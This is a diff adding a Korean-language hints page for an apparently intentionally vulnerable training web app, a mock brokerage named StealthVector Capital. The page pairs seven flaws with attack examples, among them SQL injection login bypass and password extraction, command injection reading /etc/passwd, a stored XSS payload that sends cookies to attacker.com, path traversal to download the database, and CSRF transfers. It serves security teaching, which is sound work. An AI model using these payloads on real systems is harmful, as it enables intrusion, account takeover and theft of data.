@@ -1,0 +1,112 @@
+{% extends 'base.html' %}
+{% block title %}취약점 힌트{% endblock %}
+{% block content %}
+<div class="container py-4" style="max-width:900px">
+  <h4 class="section-title mb-2">취약점 힌트 가이드</h4>
+  <p class="text-sec mb-4" style="font-size:13px">StealthVector Capital에 포함된 7가지 보안 취약점과 공격 방법 힌트입니다.</p>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #1</div>
+    <h6>SQL 인젝션 (SQL Injection)</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 로그인 페이지 (<code>/login</code>), 검색 기능 (<code>/search?q=</code>)<br><br>
+      <strong class="text-gold">공격 예시 (로그인 우회):</strong><br>
+      - 아이디: <code class="text-gold">' OR '1'='1'--</code> &nbsp;비밀번호: 아무거나<br>
+      - 아이디: <code class="text-gold">admin'--</code> &nbsp;비밀번호: 아무거나<br><br>
+      <strong class="text-gold">공격 예시 (데이터 추출 - UNION):</strong><br>
+      - 검색: <code class="text-gold">' UNION SELECT id,username,password,email,account_number,6,7 FROM users--</code><br><br>
+      <strong class="text-gold">원인:</strong> 파라미터화 쿼리(Prepared Statement) 미사용, 문자열 직접 삽입
+    </div>
+  </div>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #2</div>
+    <h6>OS 커맨드 인젝션 (OS Command Injection)</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 네트워크 진단 도구 (<code>/tools</code>)<br><br>
+      <strong class="text-gold">공격 예시 (Windows):</strong><br>
+      - <code class="text-gold">8.8.8.8 &amp; whoami</code><br>
+      - <code class="text-gold">8.8.8.8 &amp; ipconfig /all</code><br>
+      - <code class="text-gold">8.8.8.8 &amp; type C:\Windows\System32\drivers\etc\hosts</code><br><br>
+      <strong class="text-gold">공격 예시 (Linux):</strong><br>
+      - <code class="text-gold">8.8.8.8; id</code><br>
+      - <code class="text-gold">8.8.8.8 | cat /etc/passwd</code><br><br>
+      <strong class="text-gold">원인:</strong> subprocess에 shell=True + 사용자 입력 직접 삽입
+    </div>
+  </div>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #3</div>
+    <h6>XSS (Cross-Site Scripting)</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 공지사항 글쓰기 (<code>/board/write</code>), 댓글<br><br>
+      <strong class="text-gold">공격 예시 (Stored XSS):</strong><br>
+      - 게시글 내용: <code class="text-gold">&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code><br>
+      - 게시글 내용: <code class="text-gold">&lt;img src=x onerror="document.location='http://attacker.com/?c='+document.cookie"&gt;</code><br>
+      - 댓글: <code class="text-gold">&lt;script&gt;alert(1)&lt;/script&gt;</code><br><br>
+      <strong class="text-gold">원인:</strong> Jinja2 템플릿에서 <code>{{ '{{' }} content | safe {{ '}}' }}</code> 사용, 입력값 미검증
+    </div>
+  </div>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #4</div>
+    <h6>CSRF (Cross-Site Request Forgery)</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 계좌이체 (<code>/transfer</code>)<br><br>
+      <strong class="text-gold">공격 방법:</strong><br>
+      1. <a href="{{ url_for('csrf_attack') }}?target_account=TARGET&amount=1000000" class="text-gold">/csrf_attack</a> 페이지를 열면 공격 시연 페이지가 표시됩니다<br>
+      2. 피해자가 StealthVector Capital에 로그인된 상태로 이 페이지를 방문<br>
+      3. "경품 수령하기" 버튼 클릭 시 피해자 계좌에서 이체 발생<br><br>
+      <strong class="text-gold">공격 URL 예시:</strong><br>
+      <code class="text-gold">/csrf_attack?target_account=9999-000000-00&amount=5000000</code><br><br>
+      <strong class="text-gold">원인:</strong> CSRF 토큰 미구현, Referer 헤더 검증 없음
+    </div>
+  </div>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #5</div>
+    <h6>파일 업로드/다운로드 취약점</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 자료실 (<code>/files</code>)<br><br>
+      <strong class="text-gold">업로드 공격:</strong><br>
+      - 확장자 검증 없음: <code>.php</code>, <code>.py</code>, <code>.exe</code>, <code>.bat</code> 파일 업로드<br>
+      - 웹쉘 업로드 후 실행 가능 (서버 설정에 따라)<br><br>
+      <strong class="text-gold">다운로드 공격 (Path Traversal):</strong><br>
+      - <code class="text-gold">/files/download?file=../app.py</code> → 소스코드 탈취<br>
+      - <code class="text-gold">/files/download?file=../securities.db</code> → DB 전체 탈취<br>
+      - <code class="text-gold">/files/download?file=../requirements.txt</code><br><br>
+      <strong class="text-gold">원인:</strong> 파일명 검증 없음, 디렉터리 경로 제한 없음
+    </div>
+  </div>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #6</div>
+    <h6>파라미터 변조 (Parameter Tampering)</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 주식 거래 (<code>/trading</code>)<br><br>
+      <strong class="text-gold">공격 방법:</strong><br>
+      1. F12 개발자 도구 → Elements 탭<br>
+      2. 주문 폼에서 hidden 필드 찾기:<br>
+         - <code class="text-gold">&lt;input name="price" value="156700"&gt;</code> → value를 <code>1</code>로 변조<br>
+         - <code class="text-gold">&lt;input name="user_id" value="2"&gt;</code> → 다른 사용자 ID로 변조<br>
+      3. 또는 Burp Suite로 POST 요청 인터셉트 후 price=1 로 수정<br><br>
+      <strong class="text-gold">결과:</strong> 1원에 고가 주식 매수 가능, 타인 명의로 거래
+    </div>
+  </div>
+
+  <div class="hint-card">
+    <div class="hint-num">취약점 #7</div>
+    <h6>URL 접근제한 미흡 (Broken Access Control)</h6>
+    <div class="hint-body">
+      <strong class="text-gold">취약 위치:</strong> 관리자 페이지, 내 정보 페이지<br><br>
+      <strong class="text-gold">공격 예시 1 - 관리자 페이지 접근:</strong><br>
+      - 일반 사용자로 로그인 후 <a href="/admin" class="text-gold">/admin</a> 직접 접근<br>
+      - <a href="/admin/users" class="text-gold">/admin/users</a> → 전체 사용자 목록, 비밀번호 열람<br><br>
+      <strong class="text-gold">공격 예시 2 - 타인 정보 열람:</strong><br>
+      - <a href="/profile?user_id=1" class="text-gold">/profile?user_id=1</a> → 관리자 정보<br>
+      - <a href="/profile?user_id=2" class="text-gold">/profile?user_id=2</a> → 다른 사용자 정보<br><br>
+      <strong class="text-gold">원인:</strong> is_admin 권한 체크 없음, 자신의 user_id만 허용하는 검증 없음
+    </div>
+  </div>
+</div>
+{% endblock %}
